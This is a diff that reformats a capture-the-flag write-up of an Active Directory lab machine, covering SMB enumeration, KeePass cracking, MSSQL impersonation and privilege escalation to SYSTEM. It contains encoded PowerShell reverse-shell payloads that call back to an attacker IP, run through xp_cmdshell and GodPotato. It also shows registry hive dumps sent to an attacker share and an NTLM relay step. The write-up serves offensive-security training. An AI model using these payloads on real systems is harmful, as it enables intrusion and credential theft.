@@ -1,8 +1,24 @@
+---
+description: OSCP-LK Easy Active Directory
+tags:
+  - active-directory
+  - smb
+  - chisel
+  - keepass
+  - pdf
+  - godpotato
+  - tag: mssql
+    primary: true
+  - ntlmreayx
+---
+
 # New Hire
 
-# Enumeration
+{% embed url="https://www.hacksmarter.org/courses/1b2c3202-4d4f-4d4d-98ec-f7dd9c873c52/" %}
 
-## Rustscan
+## Enumeration
+
+### Rustscan
 
 ```
 └─# rustscan -a 10.1.184.115 -- -sCV -Pn -oA Nmap/nmap
@@ -128,9 +144,9 @@ Host script results:
 |_    Message signing enabled but not required
 ```
 
-- sine we got no initial creds i enumerate using `null` , `guest` creds
+* sine we got no initial creds i enumerate using `null` , `guest` creds
 
-## SMB
+### SMB
 
 ```
 └─# nxc smb 10.1.184.115 -u 'guest' -p '' --rid-brute
@@ -148,7 +164,7 @@ SMB         10.1.184.115    445    WIN-0MTGMLVOBBO  1003: WIN-0MTGMLVOBBO\SQLSer
 SMB         10.1.184.115    445    WIN-0MTGMLVOBBO  1005: WIN-0MTGMLVOBBO\sysadmin (SidTypeUser)
 ```
 
-- We can make users list using
+* We can make users list using
 
 ```
 smb: \> get cisco_b_install-guide.pdf└─# cat temp.txt | cut -d '\' -f 2 | cut -d ' ' -f 1
@@ -183,8 +199,8 @@ SMB         10.1.184.115    445    WIN-0MTGMLVOBBO  IPC$            READ        
 SMB         10.1.184.115    445    WIN-0MTGMLVOBBO  IT
 ```
 
-- We have access to `HR` share
-- I downloaded everything from `HR` share
+* We have access to `HR` share
+* I downloaded everything from `HR` share
 
 ```
 └─# smbclient //10.1.184.115/HR -U 'Guest%'
@@ -208,21 +224,17 @@ getting file \Recommendation.doc of size 60416 as Recommendation.doc (20.3 KiloB
 smb: \> exit
 ```
 
-- i found a pdf with the names of `new employees`
+* i found a pdf with the names of `new employees`
 
-![New Employees.pdf](New%20Hire/image.png)
+![New Employees.pdf](<../.gitbook/assets/image (21).png>)
 
-New Employees.pdf
+* I found a password in one of the file
 
-- I found a password in one of the file
+![employees.eml](<../.gitbook/assets/image 1 (13).png>)
 
-![employees.eml](New%20Hire/image%201.png)
-
-employees.eml
-
-- The password is for `new employees`
-- By cross checking with the names in the pdf and users we listed `tim.torner` is one of the new employee with that `temp password`
-- With the new creds i enumerated shares again
+* The password is for `new employees`
+* By cross checking with the names in the pdf and users we listed `tim.torner` is one of the new employee with that `temp password`
+* With the new creds i enumerated shares again
 
 ```
 └─# nxc smb 10.1.184.115 -u tim.torner -p '<REDACTED>!' --shares
@@ -238,7 +250,7 @@ SMB         10.1.184.115    445    WIN-0MTGMLVOBBO  IPC$            READ        
 SMB         10.1.184.115    445    WIN-0MTGMLVOBBO  IT              READ
 ```
 
-- Now we got access to new share `IT`
+* Now we got access to new share `IT`
 
 ```
 └─# smbclient //10.1.184.115/IT -U 'tim.torner%<REDACTED>'
@@ -260,25 +272,21 @@ getting file \Database.kdb of size 1996 as Database.kdb (0.9 KiloBytes/sec) (ave
 smb: \> exit
 ```
 
-- I think `Database.kdb` is the only interesting file here , So i downloaded it
-- I used `keepass2john` for getting a `hash`
+* I think `Database.kdb` is the only interesting file here , So i downloaded it
+* I used `keepass2john` for getting a `hash`
 
 ```
 keepass2john Database.kdb > keeppass.hash
 ```
 
-![Database.kdb file cracking with john](New%20Hire/image%202.png)
+![Database.kdb file cracking with john](<../.gitbook/assets/image 2 (12).png>)
 
-Database.kdb file cracking with john
+* I have already cracked it earlier i use `--show` to show the password
+* I open it with `keepass2`
 
-- I have already cracked it earlier i use `--show` to show the password
-- I open it with `keepass2`
+![Database.kdb](<../.gitbook/assets/image 3 (10).png>)
 
-![Database.kdb](New%20Hire/image%203.png)
-
-Database.kdb
-
-- I found a new cred for `fred.green`
+* I found a new cred for `fred.green`
 
 ```
 └─# nxs 10.0.18.71 -u fred.green -p '<REDACTED>'
@@ -297,10 +305,10 @@ nxs v0.4.7 10.0.18.71 · probe: 4/10 ports open · WMI, SMB, RDP, WINRM
   Scanning protocols ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:57 · 0:00:00
 ```
 
-- We see that we authenticate using `winrm` as `fred.green`
-- I logged in using winrm
+* We see that we authenticate using `winrm` as `fred.green`
+* I logged in using winrm
 
-# Shell as fred.green
+## Shell as fred.green
 
 ```
 ─# evil-winrm -i 10.0.18.71 -u fred.green -p 7ERRI9Q0YEfvJYF
@@ -313,7 +321,7 @@ Info: Connection successful
 *Evil-WinRM* PS C:\Users\fred.green\Documents>
 ```
 
-- We can see that mssql is installed and running on system
+* We can see that mssql is installed and running on system
 
 ```
 *Evil-WinRM* PS C:\> dir
@@ -413,7 +421,7 @@ Active Connections
 
 ```
 
-- I uploaded  `chisel` to access that `mssql`
+* I uploaded `chisel` to access that `mssql`
 
 ```
 *Evil-WinRM* PS C:\Users\fred.green> wget http://10.200.134.6:1112/chisel.exe -o chisel.exe
@@ -428,15 +436,15 @@ Active Connections
 └─# chisel server -p 1234 --reverse --socks5
 ```
 
-# Mssql
+## Mssql
 
-- I logged using `impacket-myssqlclient` with `proxychains`
+* I logged using `impacket-myssqlclient` with `proxychains`
 
 ```
 proxychains impacket-mssqlclient fred.green:<REDACTED>@10.0.18.71 -windows-auth
 ```
 
-- We see that we can impersonate `sa` and after impersonating i enabled `xp_cmdshell`
+* We see that we can impersonate `sa` and after impersonating i enabled `xp_cmdshell`
 
 ```
 SQL (WIN-0MTGMLVOBBO\fred.green  guest@master)> enum_impersonate
@@ -454,15 +462,15 @@ win-0mtgmlvobbo\sysadmin
 NULL
 ```
 
-# Shell as sysadmin
+## Shell as sysadmin
 
-- I run a reverse payload using powershell
+* I run a reverse payload using powershell
 
 ```
 SQL (sa  dbo@master)> xp_cmdshell powershell -e JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACIAMQAwAC4AMgAwADAALgAxADMANAAuADYAIgAsADgAOAA4ADgAKQA7ACQAcwB0AHIAZQBhAG0AIAA9ACAAJABjAGwAaQBlAG4AdAAuAEcAZQB0AFMAdAByAGUAYQBtACgAKQA7AFsAYgB5AHQAZQBbAF0AXQAkAGIAeQB0AGUAcwAgAD0AIAAwAC4ALgA2ADUANQAzADUAfAAlAHsAMAB9ADsAdwBoAGkAbABlACgAKAAkAGkAIAA9ACAAJABzAHQAcgBlAGEAbQAuAFIAZQBhAGQAKAAkAGIAeQB0AGUAcwAsACAAMAAsACAAJABiAHkAdABlAHMALgBMAGUAbgBnAHQAaAApACkAIAAtAG4AZQAgADAAKQB7ADsAJABkAGEAdABhACAAPQAgACgATgBlAHcALQBPAGIAagBlAGMAdAAgAC0AVAB5AHAAZQBOAGEAbQBlACAAUwB5AHMAdABlAG0ALgBUAGUAeAB0AC4AQQBTAEMASQBJAEUAbgBjAG8AZABpAG4AZwApAC4ARwBlAHQAUwB0AHIAaQBuAGcAKAAkAGIAeQB0AGUAcwAsADAALAAgACQAaQApADsAJABzAGUAbgBkAGIAYQBjAGsAIAA9ACAAKABpAGUAeAAgACQAZABhAHQAYQAgADIAPgAmADEAIAB8ACAATwB1AHQALQBTAHQAcgBpAG4AZwAgACkAOwAkAHMAZQBuAGQAYgBhAGMAawAyACAAPQAgACQAcwBlAG4AZABiAGEAYwBrACAAKwAgACIAUABTACAAIgAgACsAIAAoAHAAdwBkACkALgBQAGEAdABoACAAKwAgACIAPgAgACIAOwAkAHMAZQBuAGQAYgB5AHQAZQAgAD0AIAAoAFsAdABlAHgAdAAuAGUAbgBjAG8AZABpAG4AZwBdADoAOgBBAFMAQwBJAEkAKQAuAEcAZQB0AEIAeQB0AGUAcwAoACQAcwBlAG4AZABiAGEAYwBrADIAKQA7ACQAcwB0AHIAZQBhAG0ALgBXAHIAaQB0AGUAKAAkAHMAZQBuAGQAYgB5AHQAZQAsADAALAAkAHMAZQBuAGQAYgB5AHQAZQAuAEwAZQBuAGcAdABoACkAOwAkAHMAdAByAGUAYQBtAC4ARgBsAHUAcwBoACgAKQB9ADsAJABjAGwAaQBlAG4AdAAuAEMAbABvAHMAZQAoACkA
 ```
 
-- I used to `penelope` to catch the shell
+* I used to `penelope` to catch the shell
 
 ```
 └─# penelope -p 8888
@@ -504,15 +512,15 @@ Mandatory Label\High Mandatory Level Label            S-1-16-12288
 
 ```
 
-# Shell as nt authority\system
+## Shell as nt authority\system
 
-- since we have `impersonate privileges` i use `godpotato-net4` to get shell as `nt authority\system`
+* since we have `impersonate privileges` i use `godpotato-net4` to get shell as `nt authority\system`
 
 ```
 PS C:\Users\Public> ./GodPotato-NET4.exe -cmd "powershell -e JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACIAMQAwAC4AMgAwADAALgAxADMANAAuADYAIgAsADQANAA0ADQAKQA7ACQAcwB0AHIAZQBhAG0AIAA9ACAAJABjAGwAaQBlAG4AdAAuAEcAZQB0AFMAdAByAGUAYQBtACgAKQA7AFsAYgB5AHQAZQBbAF0AXQAkAGIAeQB0AGUAcwAgAD0AIAAwAC4ALgA2ADUANQAzADUAfAAlAHsAMAB9ADsAdwBoAGkAbABlACgAKAAkAGkAIAA9ACAAJABzAHQAcgBlAGEAbQAuAFIAZQBhAGQAKAAkAGIAeQB0AGUAcwAsACAAMAAsACAAJABiAHkAdABlAHMALgBMAGUAbgBnAHQAaAApACkAIAAtAG4AZQAgADAAKQB7ADsAJABkAGEAdABhACAAPQAgACgATgBlAHcALQBPAGIAagBlAGMAdAAgAC0AVAB5AHAAZQBOAGEAbQBlACAAUwB5AHMAdABlAG0ALgBUAGUAeAB0AC4AQQBTAEMASQBJAEUAbgBjAG8AZABpAG4AZwApAC4ARwBlAHQAUwB0AHIAaQBuAGcAKAAkAGIAeQB0AGUAcwAsADAALAAgACQAaQApADsAJABzAGUAbgBkAGIAYQBjAGsAIAA9ACAAKABpAGUAeAAgACQAZABhAHQAYQAgADIAPgAmADEAIAB8ACAATwB1AHQALQBTAHQAcgBpAG4AZwAgACkAOwAkAHMAZQBuAGQAYgBhAGMAawAyACAAPQAgACQAcwBlAG4AZABiAGEAYwBrACAAKwAgACIAUABTACAAIgAgACsAIAAoAHAAdwBkACkALgBQAGEAdABoACAAKwAgACIAPgAgACIAOwAkAHMAZQBuAGQAYgB5AHQAZQAgAD0AIAAoAFsAdABlAHgAdAAuAGUAbgBjAG8AZABpAG4AZwBdADoAOgBBAFMAQwBJAEkAKQAuAEcAZQB0AEIAeQB0AGUAcwAoACQAcwBlAG4AZABiAGEAYwBrADIAKQA7ACQAcwB0AHIAZQBhAG0ALgBXAHIAaQB0AGUAKAAkAHMAZQBuAGQAYgB5AHQAZQAsADAALAAkAHMAZQBuAGQAYgB5AHQAZQAuAEwAZQBuAGcAdABoACkAOwAkAHMAdAByAGUAYQBtAC4ARgBsAHUAcwBoACgAKQB9ADsAJABjAGwAaQBlAG4AdAAuAEMAbABvAHMAZQAoACkA"
 ```
 
-- I again use `penelope` to catch the shell
+* I again use `penelope` to catch the shell
 
 ```
 └─# penelope -p 4444
@@ -582,8 +590,8 @@ SeCreateSymbolicLinkPrivilege             Create symbolic links                 
 SeDelegateSessionUserImpersonatePrivilege Obtain an impersonation token for another user in the same session Enabled
 ```
 
-- Idk why i was not able to save SAM , SYSTEM , SECURITY
-- So i used the cmd option in `godpotato` to directly run the save cmd instead of getting a reverse shell
+* Idk why i was not able to save SAM , SYSTEM , SECURITY
+* So i used the cmd option in `godpotato` to directly run the save cmd instead of getting a reverse shell
 
 ```
 PS C:\Users\Public> ./GodPotato-NET4.exe -cmd "reg save HKLM\SAM \\10.200.134.6\share\SAM"
@@ -671,34 +679,28 @@ PS C:\Users\Public> ./GodPotato-NET4.exe -cmd "reg save HKLM\SECURITY \\10.200.1
 The operation completed successfully.
 ```
 
-![Local sam dump](New%20Hire/image%204.png)
+![Local sam dump](<../.gitbook/assets/image 4 (8).png>)
 
 Local sam dump
 
-- I then ran local `secretsdump`
-- Then using the local administrator hash i ran `secretsdump`
+* I then ran local `secretsdump`
+* Then using the local administrator hash i ran `secretsdump`
 
-![secretsdump](New%20Hire/image%205.png)
+![secretsdump](<../.gitbook/assets/image 5 (8).png>)
 
-secretsdump
+* We can see clear text password of `sysadmin`
 
-- We can see clear text password of `sysadmin`
+## Extra
 
-# Extra
+* While enumerating the machine in `sysadmin` reverse shell i found cleartext credential for administrator
 
-- While enumerating the machine in `sysadmin` reverse shell i found cleartext credential for administrator
+![ssh.lnk](<../.gitbook/assets/image 6 (6).png>)
 
-![ssh.lnk](New%20Hire/image%206.png)
+![lnkparse on ssh.lnk](<../.gitbook/assets/image 7 (4).png>)
 
-ssh.lnk
+{% embed url="https://pypi.org/project/LnkParse3/" %}
 
-![ssh.lnk](New%20Hire/image%207.png)
-
-ssh.lnk
-
-[LnkParse3](https://pypi.org/project/LnkParse3/)
-
-- We also could use `xp_dirtree \\\attackser-ip\pwn` to get `ntlmrelayx shell` if the user we ran `xp_dirtree` has necessary permissions `ntlmrelayx` would dump `sam`
+* We also could use `xp_dirtree \\\attackser-ip\pwn` to get `ntlmrelayx shell` if the user we ran `xp_dirtree` has necessary permissions `ntlmrelayx` would dump `sam`
 
 ```
 SQL (sa  dbo@master)> xp_dirtree \\10.200.134.6\pwn
@@ -787,5 +789,7 @@ Type help for list of commands
 
 ```
 
-- For local sam dump we have to run `ntlmrelayx` without `-i`
-- Since sysadmin is not local administrator we can’t dump sam
+* For local sam dump we have to run `ntlmrelayx` without `-i`
+* Since sysadmin is not local administrator we can’t dump sam
+
+<figure><img src="../.gitbook/assets/image (22).png" alt=""><figcaption></figcaption></figure>
